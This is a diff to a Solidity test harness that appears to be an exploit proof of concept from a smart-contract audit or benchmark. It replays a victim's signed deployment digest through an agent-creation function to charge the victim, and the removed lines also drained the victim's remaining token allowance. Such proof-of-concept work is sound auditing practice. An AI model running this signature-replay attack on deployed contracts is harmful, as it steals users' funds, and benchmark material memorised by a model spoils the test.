@@ -1,49 +1,57 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_260_L04_r1 is ExhibitHarness {
     function exploit() internal override {
-        // --- setup: admin enables payment token and cost (normal deployment config) ---
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 10 ether);
-        _impact("token_decimals", 18);
-
-        // --- victim state: signer approves blueprint and holds tokens ---
         uint256 pk = 0xA11CE;
         address victim = vm.addr(pk);
-        address attacker = makeAddr("attacker");
+        address attacker = address(0xB0B);
+        uint256 cost = 100e18;
 
-        mockToken.mint(victim, 1000 ether);
+        // Admin enables the payment token and sets the create-agent cost.
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), cost);
+
+        // Victim holds tokens and approves the protocol for the normal cost.
+        mockToken.mint(victim, 1000e18);
         vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
+        mockToken.approve(address(blueprint), cost);
 
-        // victim intends to create an agent via gasless flow; signs request
-        string memory proposal = "base64proposal";
-        string memory url = "app.crestal.network";
-        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, proposal, url);
+        // Register balances before the attack moves funds.
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+
+        _impact("token_decimals", 18);
+        _impact("cond_victim_signature", 1);
+        _impact("cond_admin_action", 1);
+
+        // Victim signs a deployment-request digest. This digest does not bind
+        // the token address or distinguish deployment from agent creation.
+        string memory base64Proposal = "base64Proposal";
+        string memory serverURL = "app.crestal.network";
+        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, base64Proposal, serverURL);
         (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
+        bytes memory signature = abi.encodePacked(r, s, v);
 
-        // --- attack: attacker front-runs the victim's signed request ---
-        _impact("cond_front_run", 1);
-        _impact("cond_victim_extra_approval", 1);
-        vm.startPrank(attacker);
-        // replay victim's signature: payment pulled from signer (victim), not caller
-        blueprint.createAgentWithTokenWithSig(projectId, proposal, address(0), url, address(mockToken), sig);
-        // attacker now drains the rest of the victim's allowance via public payWithERC20
-        blueprint.payWithERC20(address(mockToken), 990 ether, victim, attacker);
-        vm.stopPrank();
+        uint256 beforeBal = mockToken.balanceOf(victim);
 
-        uint256 stolen = mockToken.balanceOf(attacker);
-        emit log_named_uint("attacker_balance", stolen);
-        emit log_named_uint("victim_balance", mockToken.balanceOf(victim));
+        // Attacker relays the victim's signature through the agent-creation
+        // path, selecting the payment token and charging the victim.
+        vm.prank(attacker);
+        blueprint.createAgentWithTokenWithSig(
+            projectId,
+            base64Proposal,
+            address(0),
+            serverURL,
+            address(mockToken),
+            signature
+        );
 
-        // harmful outcome: victim lost all tokens (10 cost + 990 drained)
-        _impact("victim_loss", mockToken.balanceOf(attacker) + mockToken.balanceOf(address(0x7D8be0Dd8915E3511fFDDABDD631812be824f578)) - 0);
-        _impact("victim_loss", 1000 ether - mockToken.balanceOf(victim));
-        _impact("attacker_gain", stolen);
-        assertTrue(mockToken.balanceOf(victim) == 0, "victim drained");
-        assertTrue(stolen >= 990 ether, "attacker stole allowance");
+        uint256 afterBal = mockToken.balanceOf(victim);
+        assertEq(beforeBal - afterBal, cost, "victim was not charged via relayed signature");
     }
 }
